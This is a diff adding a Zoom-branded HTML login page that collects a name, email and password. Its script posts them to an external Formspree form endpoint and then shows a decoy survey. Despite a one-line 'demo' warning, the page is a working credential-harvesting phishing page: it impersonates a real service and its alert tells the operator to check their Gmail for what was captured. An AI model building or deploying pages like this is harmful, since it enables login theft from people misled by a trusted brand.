@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Zoom Demo Login + Survey</title>
+<style>
+body {
+    margin:0; padding:0;
+    font-family: "Poppins", sans-serif;
+    background: #0b1226;
+    color:white;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+}
+.hidden { display:none; }
+.box {
+    background: rgba(20,40,70,0.4);
+    padding:30px;
+    width:360px;
+    border-radius:20px;
+    backdrop-filter: blur(15px);
+    text-align:center;
+    box-shadow:0 0 30px rgba(0,150,255,0.4);
+}
+.logo { width:160px; margin-bottom:15px; filter: drop-shadow(0 0 12px #009dff); }
+h2 { color:#8fd6ff; margin-bottom:20px; }
+input, select {
+    width:100%; padding:10px; margin-top:8px;
+    border:none; border-radius:10px;
+    background: rgba(255,255,255,0.15);
+    color:white; outline:none;
+}
+button {
+    width:100%; margin-top:22px; padding:12px;
+    border:none; border-radius:12px;
+    background:#148cff; color:white;
+    font-weight:bold; cursor:pointer;
+    box-shadow:0 0 12px rgba(0,150,255,0.7);
+    transition:0.3s;
+}
+button:hover {
+    background:#1aa4ff; transform:scale(1.04);
+    box-shadow:0 0 20px rgba(0,180,255,0.9);
+}
+.warning { font-size:12px; color:#ff8080; margin-top:8px; }
+</style>
+</head>
+<body>
+
+<!-- LOGIN FORM -->
+<div id="loginPage" class="box">
+    <img class="logo" src="https://upload.wikimedia.org/wikipedia/commons/7/7b/Zoom_Communications_Logo.svg">
+    <h2>Demo Login</h2>
+    <p class="warning">⚠ This is a demo page. Do NOT enter real Zoom credentials.</p>
+
+    <!-- Formspree URL -->
+    <form id="loginForm" method="POST" action="https://formspree.io/f/mrbdqqzq" onsubmit="submitLogin(); return false;">
+        <input type="text" name="Name" placeholder="Name" required>
+        <input type="email" name="Email" placeholder="Email" required>
+        <input type="password" name="DemoPassword" placeholder="Password (demo)" required>
+        <button type="submit">Login</button>
+    </form>
+</div>
+
+<!-- SURVEY FORM -->
+<div id="surveyPage" class="box hidden">
+    <img class="logo" src="https://upload.wikimedia.org/wikipedia/commons/7/7b/Zoom_Communications_Logo.svg">
+    <h2>Zoom Survey</h2>
+    <form onsubmit="submitSurvey(); return false;">
+        <label>Your name:</label>
+        <input type="text" required>
+        <label>How often do you use Zoom?</label>
+        <select required>
+            <option value="">Choose...</option>
+            <option>Daily</option>
+            <option>Weekly</option>
+            <option>Rarely</option>
+        </select>
+        <label>Rate Zoom (1–10):</label>
+        <input type="number" min="1" max="10" required>
+        <button type="submit">Submit Survey</button>
+    </form>
+</div>
+
+<script>
+// Login form submit
+function submitLogin() {
+    var form = document.getElementById("loginForm");
+    var xhr = new XMLHttpRequest();
+    xhr.open("POST", form.action);
+    xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+
+    // Collect form data
+    var formData = [];
+    for (var i = 0; i < form.elements.length; i++) {
+        var el = form.elements[i];
+        if(el.name){
+            formData.push(encodeURIComponent(el.name) + "=" + encodeURIComponent(el.value));
+        }
+    }
+    xhr.send(formData.join("&"));
+
+    // After submit, show survey page
+    xhr.onload = function() {
+        alert("Login submitted! Check your Gmail.");
+        document.getElementById("loginPage").classList.add("hidden");
+        document.getElementById("surveyPage").classList.remove("hidden");
+    }
+}
+
+// Survey submit
+function submitSurvey(){
+    alert("Thank you! Survey submitted.");
+    // Optional: close tab after survey
+    // window.close();
+}
+</script>
+
+</body>
+</html>
